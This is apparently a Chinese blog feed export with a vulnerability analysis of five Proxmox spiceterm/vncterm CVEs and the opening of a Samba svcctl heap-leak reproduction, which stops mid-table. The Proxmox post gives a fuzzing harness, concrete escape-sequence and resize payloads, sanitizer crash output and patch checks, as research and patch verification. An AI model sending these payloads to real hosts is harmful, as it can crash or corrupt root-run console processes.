-    <content><![CDATA[<h2 id="从一个-2-mib-的-calloc-说起"><a class="anchor" href="#从一个-2-mib-的-calloc-说起">#</a> 从一个 2 MiB 的 calloc 说起</h2>
-<p>12 月 22 日 Proxmox 发布 PSA-2026-00144-1，spiceterm 3.4.3、vncterm 1.9.3 一次修掉 5 个 CVE：CVE-2026-157310（vncterm CSI 越界写）、CVE-2026-157311（spiceterm CSI 越界写）、CVE-2026-157312（spiceterm 整型溢出，9.9）、CVE-2026-157313（spiceterm 剪贴板堆越界读）、CVE-2026-157866（vncterm 内嵌 LibVNCServer 的 Tight 编码器堆溢出）。发现者 John JEAN（Wargan），修复 Fabian Grünbichler。</p>
-<a id="more"></a>
-<p>这两个程序是 PVE 里点「Console」时被拉起来的终端模拟器，跑在宿主机上、<strong>以 root 身份</strong>，每个控制台会话一个进程。所谓 guest→host 隔离，在它们这一层就是一条 pty：容器里  <code>cat</code>  出来的字节、虚拟机串口吐出来的字节，都会原样喂进宿主机 root 进程的转义序列解析器。SPICE 那条路更直接，客户端发来的 agent 消息（剪贴板、显示器尺寸）也落在同一个进程里。</p>
-<p>:::note info 一句话版<br />
-五个 CVE 里最容易复现的两条都出自同一个  <code>int</code> ： <code>spiceterm_resize()</code>  的  <code>width * total_height</code>  截成 32 位之后只剩 1/16384， <code>ESC[nP/@/S</code>  的参数则能把偏移打到 cells 前后 ±2 GiB。3.4.3 把 9 个补丁一次打完，但新加的  <code>msg_pending</code>  状态机有一个 4 GiB 的坑，粘大段文本也被顺手限制到了 2028 字节。<br />
-:::</p>
-<p>这次补丁系列一共 9 个提交，改动量不大，但味道很密：一个 32 位乘法、一个无上限的 CSI 参数、一个 off-by-one、一个「先乘后检查」。我把 3.4.2 和 3.4.3 两棵树都拉下来，用 spiceterm 自己的  <code>spiceterm.c</code>  编了个不接 SPICE 的 harness，ASan + UBSan 实测了每一条。下面把补丁、复现、以及两个公开分析里没写的副作用一起摆出来。</p>
-<table>
-<thead>
-<tr>
-<th>提交 (spiceterm)</th>
-<th>一句话</th>
-<th>对应</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td><code>4b24206</code></td>
-<td>CSI 参数计数 ≤16、数值饱和到 0xffff</td>
-<td>CVE-2026-157311</td>
-</tr>
-<tr>
-<td><code>aaf958b</code></td>
-<td>ICH ( <code>ESC[n@</code> ) off-by-one 写 8 字节</td>
-<td>同系列</td>
-</tr>
-<tr>
-<td><code>cd1c5ca</code></td>
-<td>滚动范围检查  <code>top + lines</code>  溢出</td>
-<td>同系列</td>
-</tr>
-<tr>
-<td><code>1a4035c</code></td>
-<td>resize 尺寸 clamp 到 2560×1440</td>
-<td>CVE-2026-157312</td>
-</tr>
-<tr>
-<td><code>cc5bd41</code></td>
-<td>pty 读取失败后不再拿  <code>len=-1</code>  去解析</td>
-<td>pty 健壮性</td>
-</tr>
-<tr>
-<td><code>049834f</code></td>
-<td>vdagent 分块 / 消息长度校验</td>
-<td>CVE-2026-157313</td>
-</tr>
-<tr>
-<td><code>1f060f5</code>  /  <code>86efbea</code>  /  <code>c255b47</code></td>
-<td>剪贴板、光标、环形缓冲区的内存错误</td>
-<td>同系列</td>
-</tr>
-</tbody>
-</table>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797979979891-16cge-fig1_attack_surface.png?v=2" alt="spiceterm 两条不可信输入路径与 7 个补丁的落点" /></p>
-<h2 id="把-342-343-编成-asan-harness"><a class="anchor" href="#把-342-343-编成-asan-harness">#</a> 把 3.4.2 / 3.4.3 编成 ASan harness</h2>
-<p>仓库本身很好编，依赖就三个。关键是别去接真正的 SPICE server： <code>spiceterm_putchar()</code> 、 <code>init_spiceterm()</code>  这些都在  <code>spiceterm.c</code>  里，只要把  <code>screen.c</code>  的几个绘制回调打成空函数，就能拿到一个纯粹的「字节进、内存错误出」的驱动程序。</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">apt-get install -y --no-install-recommends libspice-server-dev \</span><br><span class="line">    libspice-protocol-dev libglib2.0-dev pkg-config</span><br><span class="line">git <span class="built_in">clone</span> https://git.proxmox.com/git/spiceterm.git</span><br><span class="line"><span class="built_in">cd</span> spiceterm &amp;&amp; git worktree add ../spiceterm-vuln 4b24206^   <span class="comment"># 3.4.2 基线 ed0cf40</span></span><br><span class="line"><span class="built_in">cd</span> ../spiceterm-vuln/src</span><br><span class="line">gcc -fsanitize=address,undefined -fno-omit-frame-pointer -g -O1 \</span><br><span class="line">    $(pkg-config --cflags glib-2.0 spice-protocol spice-server) \</span><br><span class="line">    ../../harness.c input.c event_loop.c auth-pve.c -o h_vuln \</span><br><span class="line">    -lutil $(pkg-config --libs glib-2.0 spice-protocol spice-server)</span><br></pre></td></tr></table></figure>
-<p>harness 的骨架很短，就是  <code>init_spiceterm(vt, 744, 400)</code>  之后逐字节喂  <code>spiceterm_putchar()</code> ：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="meta">#<span class="meta-keyword">define</span> main spiceterm_main</span></span><br><span class="line"><span class="meta">#<span class="meta-keyword">include</span> <span class="meta-string">&quot;spiceterm.c&quot;</span></span></span><br><span class="line"><span class="meta">#<span class="meta-keyword">undef</span> main</span></span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">static</span> spiceTerm *<span class="title">mkterm</span><span class="params">(<span class="keyword">uint32_t</span> w, <span class="keyword">uint32_t</span> h)</span> </span>&#123;</span><br><span class="line">    spiceTerm *vt = g_malloc0(<span class="keyword">sizeof</span>(spiceTerm));</span><br><span class="line">    SpiceScreen *scr = g_malloc0(<span class="keyword">sizeof</span>(SpiceScreen));   <span class="comment">// 假 screen，只喂尺寸</span></span><br><span class="line">    vt-&gt;screen = scr; vt-&gt;utf8 = <span class="number">1</span>;</span><br><span class="line">    init_spiceterm(vt, w, h);                            <span class="comment">// 744x400 -&gt; 93 列 x 25 行</span></span><br><span class="line">    <span class="keyword">return</span> vt;</span><br><span class="line">&#125;</span><br><span class="line"><span class="function"><span class="keyword">static</span> <span class="keyword">void</span> <span class="title">feed</span><span class="params">(spiceTerm *vt, <span class="keyword">const</span> <span class="keyword">char</span> *s, <span class="keyword">int</span> n)</span> </span>&#123;</span><br><span class="line">    <span class="keyword">for</span> (<span class="keyword">int</span> i = <span class="number">0</span>; i &lt; n; i++) spiceterm_putchar(vt, (<span class="keyword">unsigned</span> <span class="keyword">char</span>)s[i]);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>踩了个小坑：这台机器上有个环境库在  <code>ldd</code>  里排在  <code>libasan.so</code>  前面，ASan 直接拒跑（ <code>ASan runtime does not come first in initial library list</code> ），跑的时候得  <code>LD_PRELOAD=$(gcc -print-file-name=libasan.so)</code> 。默认几何 744×400 换算下来是 93 列 × 25 行， <code>total_height = height * 20 = 500</code> ， <code>cells</code>  一次  <code>calloc</code>  是  <code>93 * 500 * 8 = 372,000</code>  字节 —— 后面所有「多少字节之外」都以这个数字为参照。</p>
-<h2 id="cve-2026-15731232-位的乘法34-gb-的界面"><a class="anchor" href="#cve-2026-15731232-位的乘法34-gb-的界面">#</a> CVE-2026-157312：32 位的乘法，34 GB 的界面</h2>
-<p>补丁  <code>1a4035c</code>  的提交信息写得很直白： <code>spiceterm_resize()</code>  的 width /height 直接来自 SPICE 客户端的  <code>VD_AGENT_MONITORS_CONFIG</code> ， <code>spice_screen_resize()</code>  会把主画面夹到  <code>MAX_WIDTH x MAX_HEIGHT</code> ，但  <code>init_spiceterm()</code>  拿到的是<strong>没夹过</strong>的原值，然后用 int 乘法算 cell 数量：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="comment">// 3.4.2, src/spiceterm.c:1507</span></span><br><span class="line">vt-&gt;cells = (TextCell *)<span class="built_in">calloc</span>(<span class="keyword">sizeof</span>(TextCell), vt-&gt;width * vt-&gt;total_height);</span><br></pre></td></tr></table></figure>
-<p>请求 524288×52432 像素： <code>width/8 = 65536</code>  列， <code>height/16 = 3277</code>  行， <code>total_height = 3277*20 = 65540</code> 。两者相乘  <code>0x100040000</code> ，截成 int32 就是 262,144 个 cell， <code>calloc(8, 262144)</code>  只给了 2,097,152 字节；而几何信息还理直气壮地写着 4,295,229,440 个 cell（34.4 GiB）。UBSan 在 init 的那行乘法和下面的清零循环各报一次：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">spiceterm.c:1507:64: runtime error: signed integer overflow: 65536 * 65540 cannot be represented in type &#x27;int&#x27;</span><br><span class="line">spiceterm.c:1509:31: runtime error: signed integer overflow: 65536 * 65540 cannot be represented in type &#x27;int&#x27;</span><br><span class="line">after resize: width=65536 height=3277 total_height=65540 cellptr=... usable=2097152</span><br></pre></td></tr></table></figure>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797980179763-ej3uf-fig2_resize_wrap.png?v=2" alt="CVE-2026-157312：int32 回绕后的 2 MiB 分配与 34.4 GiB 逻辑几何" /></p>
-<p><code>usable=2097152</code>  是  <code>malloc_usable_size()</code>  实测的分配大小。接下来写第 5 行（ <code>5 * 65536 = 327,680</code>  号 cell，字节偏移 +2.62 MB）就落在分配区外：ASan 版因为 2 MB 大分配被 allocator 留了一圈未投毒的空隙反而没响，普通  <code>-O1</code>  构建直接  <code>Segmentation fault (rc=139)</code> ；把尺寸换成  <code>1048576×65552</code> ，int32 乘积是负数， <code>calloc</code>  返回 NULL，第一个字符就死在  <code>spiceterm_putchar</code>  里（ASan 报  <code>SEGV on unknown address 0x000000100004</code> ）。</p>
-<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 挑尺寸用的小脚本：int32 回绕后还能「正且小」的组合</span></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">wrap</span>(<span class="params">w, h</span>):</span></span><br><span class="line">    cols, total = w // <span class="number">8</span>, (h // <span class="number">16</span>) * <span class="number">20</span></span><br><span class="line">    i32 = ((cols * total + <span class="number">2</span>**<span class="number">31</span>) % <span class="number">2</span>**<span class="number">32</span>) - <span class="number">2</span>**<span class="number">31</span></span><br><span class="line">    <span class="keyword">return</span> cols, total, cols * total, i32</span><br><span class="line"><span class="keyword">for</span> w, h <span class="keyword">in</span> [(<span class="number">524288</span>, <span class="number">52432</span>), (<span class="number">1048576</span>, <span class="number">26224</span>), (<span class="number">1048576</span>, <span class="number">65552</span>), (<span class="number">2097152</span>, <span class="number">65536</span>)]:</span><br><span class="line">    print(w, h, wrap(w, h))</span><br><span class="line"><span class="comment"># 524288 52432 -&gt; (65536, 65540, 4295229440, 262144)     -&gt; 2.0 MiB</span></span><br><span class="line"><span class="comment"># 1048576 26224 -&gt; (131072, 32780, 4296540160, 1572864)   -&gt; 12.0 MiB</span></span><br><span class="line"><span class="comment"># 1048576 65552 -&gt; (131072, 81940, 10740039680, -2144862208) -&gt; calloc 失败</span></span><br><span class="line"><span class="comment"># 2097152 65536 -&gt; (262144, 81920, 21474836480, 0)        -&gt; calloc(8, 0)</span></span><br></pre></td></tr></table></figure>
-<p>修复就是  <code>CLAMP(width, MIN_WIDTH, MAX_WIDTH)</code>  再按 8/16 对齐，零尺寸单独 return（客户端用 0 表示关闭显示器）。夹完之后最大 2560×1440 → 320 列 × 1800 行 = 576,000 个 cell，离 INT_MAX 差着三个数量级。</p>
-<h2 id="cve-2026-157311一个参数2-gib-的写入半径"><a class="anchor" href="#cve-2026-157311一个参数2-gib-的写入半径">#</a> CVE-2026-157311：一个参数，±2 GiB 的写入半径</h2>
-<p><code>4b24206</code>  修的是 CSI 解析器里的两件事： <code>esc_count</code>  没上限（ <code>esc_buf[16]</code> ，每个  <code>;</code>  加一，消费者还按  <code>esc_count</code>  去遍历），参数值也没上限（ <code>unsigned int</code>  里乘 10 累加，最后由各 handler 赋给  <code>int c</code> ）。修法是把计数卡在 16、数值饱和在  <code>0xffff</code> 。</p>
-<p>先看参数值。 <code>ESC[nP</code> （DCH，删字符）里  <code>c = vt-&gt;esc_buf[0]</code> ，然后  <code>if (c &gt; vt-&gt;width - vt-&gt;cx) c = ...</code>  这个「钳位」对负数是永远不会触发的 —— 负数当然小于  <code>width - cx</code> 。于是  <code>c</code>  保持负数， <code>for (x = vt-&gt;cx; x &lt; vt-&gt;width - c; x++)</code>  循环体里的  <code>src = dst + c</code>  就跑到  <code>cells</code>  前面去了。实测把 93 列终端打满， <code>n</code>  取几个值：</p>
-<table>
-<thead>
-<tr>
-<th><code>ESC[nP</code>  的 n</th>
-<th>int32 c</th>
-<th>ASan 实测</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td><code>4294967295</code>  (0xFFFFFFFF)</td>
-<td>-1</td>
-<td><code>READ of size 8 ... 8 bytes before 372000-byte region</code></td>
-</tr>
-<tr>
-<td><code>4294967294</code></td>
-<td>-2</td>
-<td>16 bytes before</td>
-</tr>
-<tr>
-<td><code>4294967200</code>  (0xFFFFFFA0)</td>
-<td>-96</td>
-<td>768 bytes before</td>
-</tr>
-<tr>
-<td><code>2147483742</code></td>
-<td>-2147483554</td>
-<td><code>width - c == INT_MAX</code> ，2^31 次迭代 → SEGV</td>
-</tr>
-<tr>
-<td><code>2147483741</code></td>
-<td>-2147483555</td>
-<td><code>width - c</code>  自身溢出成负数，循环直接不进（no-op）</td>
-</tr>
-</tbody>
-</table>
-<p>也就是说  <code>n ∈ [0x80000000, 0xFFFFFFFF]</code>  时 c 落进  <code>[-2^31, -1]</code> ，偏移由  <code>c*8</code>  精确可控，往上能读到 2 GB 之外； <code>ESC[n@</code> （ICH）走的是同一套  <code>c</code> ，只是换成写。 <code>2147483742</code>  那个边界挺有意思：差 1 就完全没有反应。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797980187377-6stv1-fig4_param_map.png?v=2" alt="CSI 参数 n 与 int32 c 的实测映射，边界在 2147483742" /></p>
-<p>再看滚动。 <code>spiceterm_scroll_up()</code>  的限幅写的是  <code>if ((top + lines) &gt;= bottom) lines = bottom - top - 1;</code> ，注释里说的  <code>top</code>  来自  <code>ESC[5;20r</code>  设的滚动区。 <code>lines</code>  取  <code>2147483647</code>  时  <code>5 + lines</code>  溢出成负数，判断漏过，巨大的  <code>lines</code>  过了后面的  <code>lines &lt; 1</code>  检查，清行循环算出的  <code>(y_base + bottom - i) % total_height</code>  变成负行号，一路往  <code>cells</code>  前面写：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ ./h_vuln csi $&#x27;\x1b[5;20r\x1b[2147483647S&#x27;</span><br><span class="line">WRITE of size 4 at 0x7f569d42351c thread T0</span><br><span class="line">    #0 spiceterm_scroll_up spiceterm.c:292</span><br><span class="line">    #1 spiceterm_putchar spiceterm.c:981</span><br><span class="line">0x7f569d42351c is located 740 bytes before 372000-byte region</span><br></pre></td></tr></table></figure>
-<p>还有那个「参数个数」： <code>ESC[</code>  后接 300 个  <code>;</code>  再接  <code>m</code> ， <code>esc_buf[i]</code>  就被读到 1280 字节的  <code>spiceTerm</code>  结构体末尾之外（结构体  <code>g_malloc0</code>  出来的正好 1280 字节）：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">READ of size 4 at 0x51a000000b80 thread T0</span><br><span class="line">    #0 spiceterm_csi_m spiceterm.c:411</span><br><span class="line">0x51a000000b80 is located 0 bytes after 1280-byte region</span><br></pre></td></tr></table></figure>
-<p>这类参数在 3.4.3 里全被  <code>MIN(v, 0xffff)</code>  和  <code>esc_count &lt; MAX_ESC_PARAMS</code>  拦住，三个 payload 重跑都是 0 条 ASan 报告。顺便一提，发行版的 changelog 里也写了  <code>vncterm</code>  的对应修复（CVE-2026-157310）， <code>vncterm.c</code>  里同样的  <code>esc_count++</code>  和  <code>* 10 + ch - '0'</code>  被同样的方式改掉，还带了同一系列里 CJK 宽字符、组合字符的越界修复（ <code>wcwidth()==0</code>  时  <code>cx-1</code>  在列 0 会退到 cells 之前）。</p>
-<h2 id="最便宜的一洞ich-的-off-by-one普通行编辑就会踩"><a class="anchor" href="#最便宜的一洞ich-的-off-by-one普通行编辑就会踩">#</a> 最便宜的一洞：ICH 的 off-by-one，普通行编辑就会踩</h2>
-<p><code>aaf958b</code>  修的是  <code>ESC[n@</code>  的循环起点： <code>x = width - c</code>  却写到  <code>x + c</code> ，第一次迭代就写到了  <code>width</code>  这一列。平时只是把下一行第一个 cell 盖掉，看不出动静；但光标走到 scrollback 环的最后一行时（ <code>y_base + cy == total_height - 1</code> ，默认几何下每 475 次换行出现一次），那一下正好落在  <code>cells</code>  的最后一格之后 8 字节：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">cx=0 cy=24 y_base=475 total_height=500 width=93  ring_row=499</span><br><span class="line">cells alloc = 372000 bytes, cells[last] index = 46499</span><br><span class="line">==...==ERROR: AddressSanitizer: heap-buffer-overflow</span><br><span class="line">WRITE of size 8 at 0x7f99eca87520 thread T0</span><br><span class="line">    #0 spiceterm_putchar spiceterm.c:1041</span><br><span class="line">0x7f99eca87520 is located 0 bytes after 372000-byte region</span><br></pre></td></tr></table></figure>
-<p>写进去的值不是常量： <code>*dst = *src</code> ， <code>src</code>  是同行最后一格，里面的字符和 8 bit 属性都来自控制台输出。提交信息里那句「Shells emit ICH during normal line editing, so no hostile input is required to hit this」不是客套 —— 这条不需要恶意 guest，宿主机上一位管理员正常在 shell 里按 Tab / 改行都有可能撞上。</p>
-<h2 id="版本矩阵"><a class="anchor" href="#版本矩阵">#</a> 版本矩阵</h2>
-<p>同一份 harness，分别链 3.4.2 基线（ <code>ed0cf40</code> ）和 3.4.3（ <code>e67ba3d</code> ），每个 payload 都是真跑一遍看 ASan 有没有报：</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797980183552-t1sg7-fig3_matrix.png?v=2" alt="3.4.2 与 3.4.3 的版本矩阵：同一 harness 真跑的结果" /></p>
-<table>
-<thead>
-<tr>
-<th>payload</th>
-<th>3.4.2</th>
-<th>3.4.3</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td><code>ESC[1@</code>  最后一行</td>
-<td>HEAP WRITE +8B</td>
-<td>clean</td>
-</tr>
-<tr>
-<td><code>ESC[4294967200P</code></td>
-<td>HEAP READ -768B</td>
-<td>clean</td>
-</tr>
-<tr>
-<td><code>ESC[5;20r ESC[2147483647S</code></td>
-<td>HEAP WRITE -740B</td>
-<td>clean</td>
-</tr>
-<tr>
-<td><code>ESC[</code>  + 300  <code>;</code>  +  <code>m</code></td>
-<td>HEAP READ struct 末尾</td>
-<td>clean</td>
-</tr>
-<tr>
-<td>MONITORS_CONFIG 524288×52432</td>
-<td>SIGSEGV</td>
-<td>clean</td>
-</tr>
-<tr>
-<td>MONITORS_CONFIG 1048576×65552</td>
-<td>calloc NULL → SEGV</td>
-<td>clean</td>
-</tr>
-</tbody>
-</table>
-<h2 id="修完之后挖到两个补丁自己的副作用"><a class="anchor" href="#修完之后挖到两个补丁自己的副作用">#</a> 修完之后：挖到两个补丁自己的副作用</h2>
-<p>:::warning 这两个点不在公开分析里<br />
-下面两条是我对 3.4.3 源码做 harness 时发现的补丁副作用：一个会让剪贴板通道在会话内永久失效，另一个把单次粘贴上限砍到 2028 字节。前者已经用真实  <code>input.c</code>  跑通，后者是按协议常量推的边界。<br />
-:::</p>
-<p><code>049834f</code>  的立场是「不分片重组了，跨 chunk 的消息直接跳过」。它引入了  <code>static uint32_t msg_pending[VDP_END_PORT]</code> ：收到  <code>msg-&gt;size &gt; avail</code>  就把差值记进去，后续 chunk 从  <code>pending</code>  里扣，直到扣完再接收新消息头。问题是  <code>msg-&gt;size</code>  是客户端给的 32 位，没做上限校验 —— 客户端发一个  <code>msg-&gt;size = 0xFFFFFF00</code> 、只有 20 字节头的  <code>VD_AGENT_CLIPBOARD</code> ， <code>pending</code>  就变成 4,294,967,040，后面这个端口上的所有 agent 消息都会被  <code>if (*pending)</code>  分支吞掉。我在  <code>vmc_write()</code>  里加了行打印，用真实的 3.4.3  <code>input.c</code>  验证：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">[dbg] dispatch type=4 size=16        &lt;- 先来一条正常剪贴板，会被分发</span><br><span class="line">[dbg] pending=4294967040, chunk swallowed   &lt;- 伪造消息之后，正常消息被吞</span><br></pre></td></tr></table></figure>
-<p>影响是有边界的：剪贴板（粘贴 / 复制）这个会话里就哑了，直到控制台会话结束重建进程；不会崩、也不会越界。但一个  <code>VM.Console</code>  用户在自己的会话里能稳定复现，算是一个小的功能型 DoS。</p>
-<p>第二个是纯边界算术。chunk 一条  <code>VDIChunkHeader</code>  + 最多  <code>VD_AGENT_MAX_DATA_SIZE</code> （2048）字节， <code>VDAgentMessage</code>  本身 20 字节， <code>avail</code>  最大 2048-20 = 2028。所以 3.4.3 之后，<strong>一次剪贴板粘贴只要超过 2028 字节就会被静默丢弃</strong>（旧版则是走到  <code>g_assert</code>  直接把进程带崩）。修 CVE-2026-157313 顺手把大段粘贴功能关掉了 —— 这两个点我没在公开分析里见过，算是给 Proxmox 报备 / 或后续补丁的素材。</p>
-<h2 id="收尾怎么查-怎么挡"><a class="anchor" href="#收尾怎么查-怎么挡">#</a> 收尾：怎么查、怎么挡</h2>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 看版本：&lt; 3.4.3 / &lt; 1.9.3 就是没修</span></span><br><span class="line">dpkg-query -W -f=<span class="string">&#x27;$&#123;Package&#125; $&#123;Version&#125;\n&#x27;</span> spiceterm vncterm</span><br><span class="line">apt update &amp;&amp; apt install --only-upgrade spiceterm vncterm</span><br><span class="line"><span class="comment"># 有崩溃痕迹的先看看内核日志</span></span><br><span class="line">dmesg | grep -iE <span class="string">&#x27;spiceterm|vncterm&#x27;</span> | tail</span><br></pre></td></tr></table></figure>
-<p>PVE 9（trixie）直接拿 3.4.3 / 1.9.3；PVE 8（bookworm）在 12 月 22 日当天还能查到只到 spiceterm 3.3.1 /vncterm 1.8.2 的包，升级完用上面两行确认。这次五个洞的门槛都低得离谱： <code>PVEVMUser</code>  自带  <code>VM.Console</code> ，能开控制台就能发  <code>VD_AGENT_MONITORS_CONFIG</code> ；而 CSI 那两条，甚至只要某个容器 / 虚拟机能往自己的 console 打字，或者管理员打开一个不可信容器的 noVNC/SPICE 控制台，root 进程就吃到了那串字节。</p>
-<p>时间线也顺一下：12 月 18 日 18:01（+0100）一连串 8 个提交推到 spiceterm.git，同日 vncterm 跟了同套修复；12 月 22 日上午升版本号 3.4.3 / 1.9.3，随后 PSA-2026-00144-1 与 5 个 CVE 一起公开。补丁 git 里都带着完整的理由、复现片段和签名，属于「被修明白了」的那种洞，值得对着 diff 自己重放一遍。</p>
-<p>:::success 复核清单</p>
-<ol>
-<li><code>dpkg-query -W spiceterm vncterm</code>  确认 ≥ 3.4.3 / ≥ 1.9.3；2. 重跑上面 4 个 ASan payload 应为 0 条报告；3. 任何仍暴露  <code>VM.Console</code>  的普通用户，都按能碰宿主机 root 的权限来审。<br />
-:::</li>
-</ol>
-<hr />
-<p>参考与延伸：</p>
-<ul>
-<li>Proxmox advisory PSA-2026-00144-1（2026-12-22）</li>
-<li><code>git.proxmox.com/git/spiceterm.git</code> ： <code>4b24206</code> 、 <code>aaf958b</code> 、 <code>cd1c5ca</code> 、 <code>1a4035c</code> 、 <code>049834f</code></li>
-<li><code>git.proxmox.com/git/vncterm.git</code> ： <code>7a23095</code> 、 <code>f68a493</code> 、 <code>49aae23</code> 、 <code>9c736e2</code> 、 <code>c105e59</code></li>
-<li>CVE-2026-157312 / 157311 / 157310 / 157313 / 157866</li>
-</ul>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>漏洞分析</tag>
-        <tag>ASan</tag>
-        <tag>Proxmox</tag>
-        <tag>spiceterm</tag>
-        <tag>CVE-2026-157312</tag>
-        <tag>CVE-2026-157311</tag>
-        <tag>CVE-2026-157310</tag>
-        <tag>整数溢出</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>Samba CVE-2026-125632 复现：36 字节的 blob，8156 字节的堆</title>
-    <url>/2026/12/22/samba-cve-2026-125632-svcctl-heap-lab/</url>
-    <content><![CDATA[<h2 id="samba-cve-2026-125632-复现36-字节的-blob8156-字节的堆"><a class="anchor" href="#samba-cve-2026-125632-复现36-字节的-blob8156-字节的堆">#</a> Samba CVE-2026-125632 复现：36 字节的 blob，8156 字节的堆</h2>
-<p>12 月 17 日 Samba 的月度安全更新一口气修了 15 个洞，里面最扎眼的是 CVE-2026-125632（CVSS 9.8）：匿名连上 IPC$、开一个 svcctl 管道、对任意一个服务发一条 QueryServiceStatusEx，就能把 rpcd_classic（root 跑的）进程堆里的 8 KiB 原样拖回来，影响 3.4.0 到 4.25.3。我把它当成一道家庭作业：不抄公开 PoC 的代码，自己写最小客户端，在只绑 loopback 的 netns 里把 Debian 13 的两个 samba 编译版本（4.22.11+dfsg-0+deb13u1 漏洞版，和修好的 u3）对着跑，把 offered 边界、worker 调度和泄露窗口从头摸了一遍。</p>
-<p>底下全部是这轮实验室里的真实输出和数字：同一条  <code>offered=8192, info_level=0, service=Spooler</code>  的请求，u1 三连回包，结构后 5090~5095 字节非零，VERDICT LEAK；u3 两次都是 0 字节非零，VERDICT ZEROED。中间还踩到了三个公开分析里没写过的边角。</p>
-<a id="more"></a>
-<h2 id="根因指针被换小长度没跟着缩"><a class="anchor" href="#根因指针被换小长度没跟着缩">#</a> 根因：指针被换小，长度没跟着缩</h2>
-<p>把两个版本的  <code>_svcctl_QueryServiceStatusEx()</code>  摆在一起，基本一眼看完。左边是 4.22.11，右边是 4.25.4：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="comment">/* source3/rpc_server/svcctl/srv_svcctl_nt.c  ——  4.22.11 漏洞版 */</span></span><br><span class="line"><span class="class"><span class="keyword">struct</span> <span class="title">SERVICE_STATUS_PROCESS</span> <span class="title">svc_stat_proc</span>;</span>      <span class="comment">/* 没清零 */</span></span><br><span class="line">DATA_BLOB blob;</span><br><span class="line">...</span><br><span class="line">ndr_push_struct_blob(&amp;blob, p-&gt;mem_ctx, &amp;svc_stat_proc,</span><br><span class="line">                     (<span class="keyword">ndr_push_flags_fn_t</span>)ndr_push_SERVICE_STATUS_PROCESS);</span><br><span class="line">                                              <span class="comment">/* blob.length == 36 */</span></span><br><span class="line">r-&gt;out.buffer = blob.data;                    <span class="comment">/* ← 指针整个被换掉 */</span></span><br><span class="line">buffer_size = <span class="keyword">sizeof</span>(struct SERVICE_STATUS_PROCESS);   <span class="comment">/* 36 */</span></span><br><span class="line">...</span><br><span class="line">buffer_size += buffer_size % <span class="number">4</span>;</span><br><span class="line">*r-&gt;out.needed = (buffer_size &gt; r-&gt;in.offered) ? buffer_size : r-&gt;in.offered;</span><br><span class="line"><span class="keyword">if</span> (buffer_size &gt; r-&gt;in.offered) <span class="keyword">return</span> WERR_INSUFFICIENT_BUFFER;</span><br><span class="line"><span class="keyword">return</span> WERR_OK;</span><br></pre></td></tr></table></figure>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="comment">/* 4.25.4 修复版 —— 关键的几行 */</span></span><br><span class="line">DATA_BLOB blob = &#123;&#125;;</span><br><span class="line"><span class="class"><span class="keyword">struct</span> <span class="title">SERVICE_STATUS_PROCESS</span> <span class="title">svc_stat_proc</span> = &#123;</span>&#125;;</span><br><span class="line">...</span><br><span class="line">buffer_size = blob.length;</span><br><span class="line">*r-&gt;out.needed = (buffer_size &gt; r-&gt;in.offered) ? buffer_size : r-&gt;in.offered;</span><br><span class="line"><span class="keyword">if</span> (buffer_size &gt; r-&gt;in.offered) <span class="keyword">return</span> WERR_INSUFFICIENT_BUFFER;</span><br><span class="line"><span class="keyword">if</span> (blob.length &gt; r-&gt;in.offered) <span class="keyword">return</span> WERR_INSUFFICIENT_BUFFER;</span><br><span class="line"><span class="built_in">memcpy</span>(r-&gt;out.buffer, blob.data, blob.length);</span><br><span class="line">data_blob_free(&amp;blob);</span><br></pre></td></tr></table></figure>
-<p>看懂这两段只要知道三件事：</p>
-<ol>
-<li>生成的 NDR 服务端 stub 在调 handler 之前，早就按  <code>r-&gt;in.offered</code>  分配好了  <code>r-&gt;out.buffer</code> （而且是清零的，后面有实测证据）。</li>
-<li>handler 把这个  <code>r-&gt;out.buffer</code>  从 8192 字节的大缓冲改指成了 36 字节的 NDR blob，同时把  <code>*r-&gt;out.needed</code>  设成  <code>max(36, offered) = offered</code> 。</li>
-<li>序列化回包时，marshaller 照着  <code>needed</code>  从  <code>r-&gt;out.buffer</code>  读  <code>offered</code>  字节：前 36 字节是真数据，后面 8156 字节就是这块 blob 之后的堆里有什么读什么。</li>
-</ol>
-<p>所以它不太像 &quot;忘了清空输出缓冲&quot; 那种老掉牙的 uninitialized memory，而是指针被换小以后长度没跟着缩，属于指针 / 长度脱钩。图 1 画了这条链路。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797976755844-dg089-blog_4hao_fig1_pointer_swap.png?v=2" alt="svcctl QueryServiceStatusEx 指针替换导致 8156 字节越界读" /></p>
-<h2 id="offered-边界第一个泄露字节在-offset-39"><a class="anchor" href="#offered-边界第一个泄露字节在-offset-39">#</a> offered 边界：第一个泄露字节在 offset 39</h2>
-<p>为了把 &quot;能漏多少&quot; 画成曲线，我把 offered 从 0 扫到 9000，每个尺寸取一次非零字节数（Spooler 和 NETLOGON 两个服务都测了，走向一致）。</p>
-<table>
-<thead>
-<tr>
-<th style="text-align:right">offered</th>
-<th style="text-align:right">返回长度</th>
-<th>werr</th>
-<th style="text-align:right">36 B 之后非零字节（Spooler）</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td style="text-align:right">0 / 1 / 35</td>
